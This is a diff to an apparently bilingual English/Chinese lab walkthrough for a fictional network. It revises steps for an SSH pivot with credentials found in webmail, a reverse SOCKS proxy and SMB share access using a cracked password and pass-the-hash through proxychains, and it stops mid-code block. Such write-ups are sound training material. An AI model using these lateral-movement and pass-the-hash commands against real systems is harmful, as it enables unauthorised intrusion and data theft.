@@ -105,8 +105,9 @@ Log in to webmail as `sysadmin` / `sierra117`. (The `devuser` digest `09c2236240
 **ZH.** webmail 收件匣裡那封主旨為 *「LEDGER Terminal Access (old creds, deprecated?)」* 的信指出：自變更 **SYS-4419** 起，gateway 的 SSH 認證跟 ROSTER 拆開，`sysadmin` 密碼被重設成暫時密碼 **`Ldgr-Duty#4471`**。這才是 RELAY 真正的 SSH 憑證——舊的 `admin123` 已失效（現在每台主機各自一組密碼）。
 
 ```bash
-# From the FRONTIER shell (RELAY is 10.10.0.12, no host port):
-ssh sysadmin@10.10.0.12      # password: Ldgr-Duty#4471
+# From the FRONTIER shell. FRONTIER only sits on the DMZ, so use the DMZ address
+# (10.10.0.12 is the internal side and is not reachable from here):
+ssh sysadmin@172.20.1.12     # password: Ldgr-Duty#4471
 ```
 
 **EN.** Set up a reverse dynamic SOCKS proxy so attacker tools can reach the internal net:
@@ -152,22 +153,22 @@ hashcat -m 1000 -a 0 smb.hash /usr/share/wordlists/rockyou.txt
 
 ## 6. ARCHIVE SMB / ARCHIVE SMB
 
-**EN.** The ARCHIVE SMB share (`cairn.internal`, `sysadmin`) accepts the cracked password **`microfilm`**, or the NT hash directly via pass-the-hash. The server speaks only SMB1/NT1.
+**EN.** The ARCHIVE SMB share (`cairn.internal`, `sysadmin`) accepts the cracked password **`microfilm`**, or the NT hash directly via pass-the-hash. The server accepts everything from SMB1 up to SMB3, so a default `smbclient` connects as is.
 
-**ZH.** ARCHIVE 的 SMB 分享（`cairn.internal`、`sysadmin`）吃破解出來的密碼 **`microfilm`**，或直接用 NT hash 做 pass-the-hash。該 server 只講 SMB1/NT1。
+**ZH.** ARCHIVE 的 SMB 分享（`cairn.internal`、`sysadmin`）吃破解出來的密碼 **`microfilm`**，或直接用 NT hash 做 pass-the-hash。該 server 從 SMB1 到 SMB3 都收，`smbclient` 用預設參數就能連。
 
 ```bash
 # With the cracked password
-proxychains4 smbclient -m NT1 //cairn.internal/confidential -U sysadmin%microfilm
+proxychains4 smbclient //cairn.internal/confidential -U sysadmin%microfilm
 
 # Pass-the-hash (no plaintext)
-proxychains4 smbclient //cairn.internal/confidential -U sysadmin \
-    --pw-nt-hash 094a00b344f30bd97254e4626887f893
+proxychains4 smbclient //cairn.internal/confidential \
+    -U 'sysadmin%094a00b344f30bd97254e4626887f893' --pw-nt-hash
 ```
 
-**EN.** On a newer `smbclient` that rejects `-m NT1` with `NT_STATUS_INVALID_PARAMETER_MIX`, force the protocol range explicitly instead:
+**EN.** Do not add `-m NT1`: current `smbclient` versions refuse it with `NT_STATUS_INVALID_PARAMETER_MIX`. To force SMB1 on purpose, set both ends of the range:
 
-**ZH.** 若較新版 `smbclient` 用 `-m NT1` 會噴 `NT_STATUS_INVALID_PARAMETER_MIX`，改用明確的協定範圍：
+**ZH.** 不要加 `-m NT1`，新版 `smbclient` 會噴 `NT_STATUS_INVALID_PARAMETER_MIX`。真的要強制走 SMB1，就把範圍兩端都設好：
 
 ```bash
 smbclient //cairn.internal/confidential -U sysadmin%microfilm \
